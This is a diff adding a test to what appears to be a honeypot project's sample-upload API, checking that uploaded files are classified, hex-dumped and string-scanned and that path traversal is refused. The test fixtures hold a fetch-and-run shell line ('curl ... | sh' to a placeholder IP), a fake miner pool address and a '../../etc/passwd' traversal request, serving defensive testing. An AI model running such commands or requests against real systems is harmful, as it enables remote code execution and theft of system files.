@@ -110,3 +110,28 @@ def test_purge_removes_simulated_rows(seeded):
     db = seeded.conn
     assert db.execute("SELECT COUNT(*) FROM events WHERE sensor = ?", (SENSOR,)).fetchone()[0] == 0
     assert db.execute("SELECT COUNT(*) FROM ips").fetchone()[0] == 0
+
+
+def test_samples(client, seeded, settings):
+    from beeflag.sensors.uploads import save_sample
+
+    script = b"#!/bin/sh\ncurl -s http://198.51.100.7/x | sh\n"
+    elf = b"\x7fELF\x02\x01\x01" + b"\0" * 40 + b"stratum+tcp://pool.example:3333\0" + b"\x01" * 64
+    for data, path in ((script, "(stdin script)"), (elf, "/var/tmp/kit")):
+        sha = save_sample(settings.data_dir, data)
+        seeded.record_ssh_upload("s1", SENSOR, "203.0.113.9", 4000, path=path, size=len(data),
+                                 sha256=sha, method="sftp", command=f"sftp> put {path}")
+    listing = client.get("/api/samples").json()
+    kinds = {i["path"]: i["kind"] for i in listing["items"]}
+    assert kinds["(stdin script)"] == "script" and kinds["/var/tmp/kit"] == "elf"
+    assert listing["unique"] == 2
+
+    sha_script = save_sample(settings.data_dir, script)
+    detail = client.get(f"/api/samples/{sha_script}").json()
+    assert detail["kind"] == "script" and "curl -s" in detail["text"]
+    detail = client.get(f"/api/samples/{save_sample(settings.data_dir, elf)}").json()
+    assert detail["hexdump"].startswith("00000000  7f 45 4c 46")
+    assert any("stratum+tcp" in s for s in detail["interesting"])
+
+    assert client.get("/api/samples/../../etc/passwd").status_code == 404
+    assert client.get("/api/samples/" + "0" * 64).status_code == 404
